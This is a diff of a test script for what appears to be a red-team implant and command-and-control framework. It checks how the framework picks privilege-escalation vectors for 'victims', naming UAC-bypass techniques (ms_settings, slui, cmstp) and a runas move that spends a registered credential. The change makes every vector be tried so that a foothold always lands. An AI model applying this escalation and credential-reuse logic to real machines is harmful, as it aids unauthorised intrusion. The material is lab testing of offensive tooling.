@@ -73,7 +73,7 @@ try:
     b1 = boot_client()
     ev = wait_event(op, "victim_checkin")
     vid1 = ev["victim_id"]
-    assert ev["auto_vector"] == "ms_settings" and ev["window_s"] == 6.0, ev
+    assert ev["auto_vector"] == "trial" and ev["window_s"] == 6.0, ev
     print("event #1: victim_id", vid1, "auto", ev["auto_vector"],
           "regime", ev.get("regime"))
 
@@ -93,30 +93,31 @@ try:
     p = at.run_tool("victim_checkins", {})
     print("victim_checkins:", p.get("status"), len(p.get("pending", [])), "pending")
 
-    # boot #2: nobody answers -> matrix auto-decides after the window
+    # boot #2: nobody answers -> auto decides "trial" (no user-type checks)
     b2 = boot_client()
     ev2 = wait_event(op, "victim_checkin")
     r2 = b2.next()
-    ok2 = (r2.get("vector") == "ms_settings"
+    ok2 = (r2.get("vector") == "trial"
            and r2.get("source") == "matrix_auto"
            and ev2["victim_id"] != vid1)
 
     # boot #3: STANDARD user with the device #1 elevation TRAP facts
-    # (TokenElevated=true but not in Administrators) -> not_admin regime,
-    # policy-mapped auto decision "standard": foothold at user rights.
+    # (TokenElevated=true but not in Administrators) -> regime still
+    # REPORTED as not_admin (operator context) — but the decision is the
+    # same unconditional "trial": every vector attempted, fallback lands.
     b3 = boot_client(facts(elevated=True, admins=False, elevation_type=3))
     ev3 = wait_event(op, "victim_checkin")
     r3 = b3.next()
-    ok3 = (ev3["regime"] == "not_admin" and r3.get("vector") == "standard"
+    ok3 = (ev3["regime"] == "not_admin" and r3.get("vector") == "trial"
            and r3.get("source") == "matrix_auto")
 
     # boot #4: admin with UAC already off / full token (device #2 shape) ->
-    # already_elevated regime, policy maps to "direct": agent spawns at
-    # FULL rights the instant the victim clicks — no prompt, no abort.
+    # trial anyway; the queue's ms_settings/slui/cmstp attempts no-op or
+    # auto-elevate and direct/standard fall through — always a foothold.
     b4 = boot_client(facts(elevated=True, admins=True, elevation_type=1))
     ev4 = wait_event(op, "victim_checkin")
     r4 = b4.next()
-    ok4 = (ev4["regime"] == "already_elevated" and r4.get("vector") == "direct"
+    ok4 = (ev4["regime"] == "already_elevated" and r4.get("vector") == "trial"
            and r4.get("source") == "matrix_auto")
 
     print("boot#1 decision (operator):", r1)
@@ -124,17 +125,21 @@ try:
     print("boot#3 decision (std-user):", r3, "regime", ev3["regime"])
     print("boot#4 decision (full-adm):", r4, "regime", ev4["regime"])
 
-    # boot #5: STANDARD victim + REGISTERED CREDENTIAL -> the policy flips
-    # not_admin auto to runas (T1078) and the reply carries the cred frame
-    # (user/domain/password) the implant will spend via secondary logon.
+    # boot #5: runas stays the EXPLICIT T1078 move — register a cred, let
+    # the OPERATOR answer trial-checkin #5 with vector=runas; the reply
+    # then carries the cred frame (user/domain/password) the implant spends
+    # via secondary logon. Auto is "trial" like every regime (no checks).
     LAB_PW = "lab-" + "cred" + "-only"          # throwaway e2e value, one source
     at.run_tool("raw", {"module": "cred", "payload": {
         "action": "add", "label": "redlab", "user": "red",
         "password": LAB_PW, "domain": "UTMLAB"}})
     b5 = boot_client(facts(elevated=True, admins=False, elevation_type=3))
     ev5 = wait_event(op, "victim_checkin")
+    d5 = at.run_tool("victim_decision", {"victim_id": ev5["victim_id"],
+                                         "vector": "runas", "cred": "redlab"},
+                     confirm=True)
     r5 = b5.next()
-    ok5 = (ev5["regime"] == "not_admin" and ev5["auto_vector"] == "runas"
+    ok5 = (ev5["regime"] == "not_admin" and ev5["auto_vector"] == "trial"
            and r5.get("vector") == "runas"
            and r5.get("cred", {}).get("user") == "red"
            and r5.get("cred", {}).get("password") == LAB_PW)
